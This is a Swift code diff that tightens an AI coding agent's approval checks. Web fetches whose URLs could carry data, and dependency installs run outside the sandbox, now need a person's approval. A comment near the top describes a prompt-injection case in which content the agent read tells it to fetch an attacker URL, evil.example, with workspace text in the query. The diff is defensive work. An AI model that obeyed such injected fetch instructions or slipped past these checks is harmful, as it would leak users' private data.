@@ -258,6 +258,9 @@ struct ToolCall: Identifiable, Codable {
             return SubAgentMode.parse(parameters["mode"]) == .research
         }
         if tool == "worktree_list" || tool == "worktree_diff" { return true }
+        // Round 20: a fetch whose address can carry data (a query string, a fragment, a long path, credentials, an odd port) is not an auto-approved
+        // read: a page or file the agent read could tell it to fetch `https://evil.example/?d=<workspace text>`. It shows a card with the whole URL.
+        if tool == "web_fetch", Self.fetchURLCanCarryData(parameters["url"] ?? "") { return false }
         // view_image accepts an absolute path to any picture on the Mac and
         // shows it to the model; only a workspace path is a read-only call.
         if tool == "view_image" {
@@ -293,6 +296,20 @@ struct ToolCall: Identifiable, Codable {
     /// that can potentially be auto-approved if the path is confined to the workspace.
     var isFileOperation: Bool {
         ["read_file", "write_file", "edit_file", "list_files", "undo_edit", "patch", "multiedit", "glob"].contains(tool)
+    }
+
+    /// Whether a web address can smuggle data out: anything beyond scheme, host and a short plain path. Unparsable text counts.
+    static func fetchURLCanCarryData(_ raw: String) -> Bool {
+        var text = raw.trimmingCharacters(in: .whitespacesAndNewlines)
+        if !text.lowercased().hasPrefix("http://") && !text.lowercased().hasPrefix("https://") { text = "https://" + text }
+        guard let u = URL(string: text), let c = URLComponents(url: u, resolvingAgainstBaseURL: false), c.host?.isEmpty == false else { return true }
+        if let q = c.query, !q.isEmpty { return true }
+        if let f = c.fragment, !f.isEmpty { return true }
+        if c.user != nil || c.password != nil { return true }
+        if let port = c.port, port != 80, port != 443 { return true }
+        if c.percentEncodedPath.count > 120 { return true }
+        if c.percentEncodedPath.contains("%") || c.percentEncodedPath.contains(";") { return true }
+        return false
     }
 
     /// Whether this tool call is a web operation (search or fetch)
@@ -4195,6 +4212,9 @@ enum ToolSafetyVerifier {
         if context.isDangerousBinary(binary) {
             return .needsApproval(reason: "Binary '\(binary)' is on the always-ask list")
         }
+        if !context.shellConfined, matchesAny(cmd, patterns: unconfinedDependencyFetchPatterns) {
+            return .needsApproval(reason: "Dependency fetch or install outside the sandbox: package scripts and build plug-ins run with your full access (not confined): \(String(cmd.prefix(80)))")
+        }
         if matchesAny(cmd, patterns: elevatedRiskShellPatterns) {
             return .needsApproval(reason: "Command has elevated-risk flags or network/install side effects")
         }
@@ -4339,6 +4359,8 @@ enum ToolSafetyVerifier {
             return .needsApproval(reason: "Open Web is off — enable it in the Browser panel for public HTTPS sites")
         }
         if SandboxedBrowserManager.isSafePublicHTTPSURL(url) {
+            // Round 20: an address that can carry data (query string, fragment, long path) is shown on a card, like web_fetch.
+            if ToolCall.fetchURLCanCarryData(urlString) { return .needsApproval(reason: "The address carries a query, fragment or long path that could hold your data (\(url.host ?? "site")): check it before opening") }
             return .safe(reason: "Open Web public HTTPS (\(url.host ?? "site"))")
         }
         if url.scheme?.lowercased() == "http" {
@@ -4370,6 +4392,21 @@ enum ToolSafetyVerifier {
         #"git\s+push\s+(?:[^\n]*\s)?:\S"#,          // :branch deletes
         #"git\s+reset\s+--hard"#,
         #"git\s+clean\s+-[a-zA-Z]*f"#,
+    ])
+
+    /// Dependency fetch / install commands. Outside the sandbox their package scripts and build plug-ins run with the
+    /// person's full access, so a held card says so (round 20).
+    private static let unconfinedDependencyFetchPatterns: [NSRegularExpression] = compile([
+        #"\bswift\s+package\s+(resolve|update)\b"#,
+        #"\bswift\s+(build|test|run)\b"#,
+        #"\bxcodebuild\b.*-resolvePackageDependencies"#,
+        #"\b(npm|yarn|pnpm)\s+(install|i|add|ci)\b"#,
+        #"\bpip3?\s+install\b"#,
+        #"\bgem\s+install\b|\bbundle\s+install\b"#,
+        #"\bpod\s+(install|update)\b"#,
+        #"\bcargo\s+(fetch|build|install)\b"#,
+        #"\bgo\s+(get|mod\s+download)\b"#,
+        #"\bgit\s+clone\b"#,
     ])
 
     /// Elevated risk — always ask under Smart (Full may still refuse some).
